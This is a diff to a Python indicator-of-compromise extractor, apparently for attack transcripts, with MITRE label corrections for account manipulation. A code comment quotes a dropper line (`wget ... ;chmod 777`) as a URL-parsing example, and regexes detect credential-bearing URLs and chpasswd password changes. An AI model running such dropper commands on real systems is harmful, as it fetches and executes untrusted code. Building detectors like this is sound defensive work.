@@ -62,7 +62,10 @@ _CREDENTIAL_URL_RE = re.compile(r"(?i)(https?://)([^/\s:@]+):([^/\s@]+)@")
 _CHPASSWD_CREDENTIAL_RE = re.compile(
     r"(?i)(\b(?:echo|printf)\s+)([\"']?)([a-z_][a-z0-9_.-]{0,31}):([^|\"'\r\n]{1,512})(\2)(\s*\|\s*chpasswd\b)"
 )
-_URL_RE = re.compile(r"(?i)\bhttps?://[^\s<>'\"]{1,512}")
+# #4254: a URL ends at whitespace or at a shell metacharacter, so the dropper line
+# `wget http://h:80/i;chmod 777 i` yields `http://h:80/i`, not `http://h:80/i;chmod`.
+# A lone `&` stays (it separates query parameters); `&&` ends the URL.
+_URL_RE = re.compile(r"(?i)\bhttps?://(?:[^\s<>'\"`;|&()]|&(?!&)){1,512}")
 _IP_RE = re.compile(r"(?<![\w:])(?:\d{1,3}\.){3}\d{1,3}(?![\w:])")
 _DOMAIN_RE = re.compile(
     r"(?i)(?<![\w.-])(?:[a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+(?:test|invalid|example|com|net|org|io)(?![\w.-])"
@@ -283,7 +286,7 @@ def extract_iocs(text: str) -> list[str]:
     """Extract only bounded network/hash indicators literally present in text."""
     found: set[str] = set()
     for match in _URL_RE.findall(text):
-        found.add(match.rstrip(".,;)]}"))
+        found.add(match.rstrip(".,;)]}&"))
     for match in _IP_RE.findall(text):
         try:
             found.add(str(ipaddress.ip_address(match)))
@@ -360,6 +363,17 @@ def postprocess_annotation(annotation: AnnotationT, evidence: str) -> tuple[Anno
                 grounded_mitre.append("T1548.003")
         if "T1563.001" in grounded_mitre and not _SSH_HIJACK_RE.search(evidence):
             grounded_mitre.remove("T1563.001")
+            corrected_mitre = True
+        # #4253: Account Manipulation is only stored when the transcript shows it. The
+        # model reports T1098/T1098.004 on ordinary download-and-run droppers; the
+        # parent ID is kept when either child behaviour is present.
+        ssh_keys = bool(_SSH_PERSISTENCE_RE.search(evidence))
+        credential_change = bool(_ACCOUNT_CREDENTIAL_CHANGE_RE.search(evidence))
+        if "T1098.004" in grounded_mitre and not ssh_keys:
+            grounded_mitre.remove("T1098.004")
+            corrected_mitre = True
+        if "T1098" in grounded_mitre and not (credential_change or ssh_keys):
+            grounded_mitre.remove("T1098")
             corrected_mitre = True
         if persistence_evidence:
             updates["intent"] = "persistence"
